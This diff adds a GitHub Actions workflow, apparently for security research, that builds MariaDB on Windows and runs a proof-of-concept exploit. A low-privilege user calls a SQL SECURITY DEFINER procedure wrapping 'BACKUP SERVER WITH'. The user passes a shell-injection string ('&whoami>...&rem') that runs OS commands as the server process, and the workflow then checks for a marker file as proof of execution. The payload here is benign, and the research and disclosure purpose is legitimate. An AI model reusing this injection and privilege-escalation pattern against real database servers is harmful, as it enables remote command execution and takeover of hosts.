@@ -1,0 +1,180 @@
+name: MariaDB BACKUP SERVER Windows DEFINER E2E
+
+on:
+  push:
+    branches:
+      - security-research/mariadb-backup-rce-win-definer
+
+permissions:
+  contents: read
+
+jobs:
+  windows-definer-e2e:
+    name: Verify EXECUTE-only caller through SQL SECURITY DEFINER
+    runs-on: windows-2025
+    timeout-minutes: 90
+
+    steps:
+      - name: Checkout harness branch
+        uses: actions/checkout@v6
+        with:
+          fetch-depth: 1
+
+      - name: Checkout pinned MariaDB source
+        uses: actions/checkout@v6
+        with:
+          repository: MariaDB/server
+          ref: 1ef842e9c38418755d751d963eda6b2fa56cf4b5
+          path: mariadb
+          fetch-depth: 1
+
+      - name: Configure Git for MariaDB Windows tests
+        shell: pwsh
+        run: |
+          git config --global core.autocrlf input
+          git -C mariadb config submodule.storage/columnstore/columnstore.update none
+          git -C mariadb config submodule.storage/maria/libmarias3.update none
+          git -C mariadb config submodule.storage/rocksdb/rocksdb.update none
+          git -C mariadb config submodule.wsrep-lib.update none
+
+      - name: Install WinFlexBison
+        id: bison
+        uses: MariaDB/server/.github/actions/winflexbison@1ef842e9c38418755d751d963eda6b2fa56cf4b5
+
+      - name: Build pinned MariaDB source
+        shell: pwsh
+        run: |
+          Set-Location "$env:GITHUB_WORKSPACE\mariadb"
+          New-Item -ItemType Directory -Force -Path bld | Out-Null
+          Set-Location bld
+          cmake .. -DWITH_SSL=bundled `
+            -DPLUGIN_COLUMNSTORE=NO `
+            -DPLUGIN_CONNECT=NO `
+            -DPLUGIN_MROONGA=NO `
+            -DPLUGIN_OQGRAPH=NO `
+            -DPLUGIN_ROCKSDB=NO `
+            -DPLUGIN_SPIDER=NO `
+            -DPLUGIN_SPHINX=NO
+          if ($LASTEXITCODE -ne 0) { throw "CMake configure failed: $LASTEXITCODE" }
+          cmake --build . --config Debug --verbose -- -m
+          if ($LASTEXITCODE -ne 0) { throw "MariaDB build failed: $LASTEXITCODE" }
+
+      - name: Save WinFlexBison cache
+        uses: MariaDB/server/.github/actions/winflexbison-save@1ef842e9c38418755d751d963eda6b2fa56cf4b5
+        with:
+          key: ${{ steps.bison.outputs.key }}
+          fresh: ${{ steps.bison.outputs.fresh }}
+
+      - name: Run EXECUTE-only DEFINER probe
+        shell: pwsh
+        run: |
+          $markerDirs = @($env:TEMP, $env:RUNNER_TEMP, $env:GITHUB_WORKSPACE, 'C:\Windows\Temp') | Select-Object -Unique
+          foreach ($dir in $markerDirs) {
+            Remove-Item -LiteralPath (Join-Path $dir 'maria-definer-rce-proof.txt') -Force -ErrorAction SilentlyContinue
+          }
+
+          $test = @'
+          --disable_query_log
+          --disable_result_log
+          DROP PROCEDURE IF EXISTS test.backup_proxy;
+          DROP USER IF EXISTS 'backup_low'@'localhost';
+          DROP USER IF EXISTS 'backup_admin'@'localhost';
+
+          CREATE USER 'backup_admin'@'localhost' IDENTIFIED BY 'definer-pass';
+          GRANT RELOAD, SELECT ON *.* TO 'backup_admin'@'localhost';
+
+          CREATE USER 'backup_low'@'localhost' IDENTIFIED BY 'low-pass';
+
+          delimiter |;
+          CREATE DEFINER='backup_admin'@'localhost'
+          PROCEDURE test.backup_proxy(IN helper VARCHAR(512))
+          SQL SECURITY DEFINER
+          BEGIN
+            EXECUTE IMMEDIATE CONCAT('BACKUP SERVER WITH ', QUOTE(helper));
+          END|
+          delimiter ;|
+
+          GRANT EXECUTE ON PROCEDURE test.backup_proxy TO 'backup_admin'@'localhost';
+          GRANT EXECUTE ON PROCEDURE test.backup_proxy TO 'backup_low'@'localhost';
+
+          --connect low_privilege,localhost,backup_low,low-pass,test
+          SELECT CURRENT_USER();
+          SHOW GRANTS;
+          CALL test.backup_proxy('no-helper&pushd %TEMP%&whoami>maria-definer-rce-proof.txt&popd&sort>NUL&rem');
+          --disconnect low_privilege
+
+          --connection default
+          DROP PROCEDURE test.backup_proxy;
+          DROP USER 'backup_low'@'localhost';
+          DROP USER 'backup_admin'@'localhost';
+          '@
+
+          $suite = Join-Path $env:GITHUB_WORKSPACE 'mariadb\mysql-test\suite\backup'
+          [System.IO.File]::WriteAllText((Join-Path $suite 'backup_win_definer_rce_marker.test'), $test)
+          [System.IO.File]::WriteAllText((Join-Path $suite 'backup_win_definer_rce_marker.result'), '')
+
+          $env:PATH = "C:\Strawberry\perl\bin;$env:PATH;C:\Program Files (x86)\Windows Kits\10\Debuggers\x64"
+          $env:MTR_TESTCASE_TIMEOUT = '2'
+          Set-Location "$env:GITHUB_WORKSPACE\mariadb"
+          perl bld\mysql-test\mysql-test-run.pl --parallel=1 --suite=backup backup_win_definer_rce_marker
+          $mtrExit = $LASTEXITCODE
+          "mtr_exit_code=$mtrExit" | Set-Content -LiteralPath (Join-Path $env:RUNNER_TEMP 'mtr-definer-result.txt')
+          if ($mtrExit -ne 0) {
+            Write-Warning "MTR returned $mtrExit; marker verification is the final execution criterion."
+          }
+          $global:LASTEXITCODE = 0
+          exit 0
+
+      - name: Verify low-privilege OS command execution
+        shell: pwsh
+        run: |
+          $markerDirs = @($env:TEMP, $env:RUNNER_TEMP, $env:GITHUB_WORKSPACE, 'C:\Windows\Temp') | Select-Object -Unique
+          $marker = $null
+          foreach ($dir in $markerDirs) {
+            $candidate = Join-Path $dir 'maria-definer-rce-proof.txt'
+            if (Test-Path -LiteralPath $candidate) {
+              $marker = $candidate
+              break
+            }
+          }
+          if (-not $marker) {
+            throw 'No whoami marker was found. EXECUTE-only DEFINER path is NOT confirmed.'
+          }
+
+          $identity = (Get-Content -LiteralPath $marker -Raw).Trim()
+          if ([string]::IsNullOrWhiteSpace($identity)) {
+            throw "Marker file exists but contains no OS identity: $marker"
+          }
+
+          Copy-Item -LiteralPath $marker -Destination (Join-Path $env:RUNNER_TEMP 'maria-definer-rce-proof.txt') -Force
+          $evidence = Join-Path $env:RUNNER_TEMP 'mariadb-backup-definer-evidence.txt'
+          @(
+            'result=PASS'
+            'source_repository=MariaDB/server'
+            'source_commit=1ef842e9c38418755d751d963eda6b2fa56cf4b5'
+            'platform=windows-2025'
+            'caller=backup_low@localhost'
+            'caller_privilege=EXECUTE ON PROCEDURE test.backup_proxy only'
+            'definer=backup_admin@localhost'
+            'definer_privileges=global RELOAD, SELECT; EXECUTE ON PROCEDURE'
+            'wrapper=SQL SECURITY DEFINER plus EXECUTE IMMEDIATE'
+            "marker_path=$marker"
+            "server_process_identity=$identity"
+          ) | Set-Content -LiteralPath $evidence
+          Get-Content -LiteralPath $evidence
+          "## MariaDB BACKUP SERVER EXECUTE-only DEFINER E2E" | Out-File -FilePath $env:GITHUB_STEP_SUMMARY -Append
+          Get-Content -LiteralPath $evidence | Out-File -FilePath $env:GITHUB_STEP_SUMMARY -Append
+
+      - name: Upload evidence and MTR diagnostics
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: mariadb-backup-definer-windows-e2e
+          path: |
+            ${{ runner.temp }}\maria-definer-rce-proof.txt
+            ${{ runner.temp }}\mariadb-backup-definer-evidence.txt
+            ${{ runner.temp }}\mtr-definer-result.txt
+            ${{ github.workspace }}\mariadb\bld\mysql-test\var\log\backup_win_definer_rce_marker.log
+            ${{ github.workspace }}\mariadb\bld\mysql-test\var\log\mysqld.1.err
+          if-no-files-found: warn
+          retention-days: 7
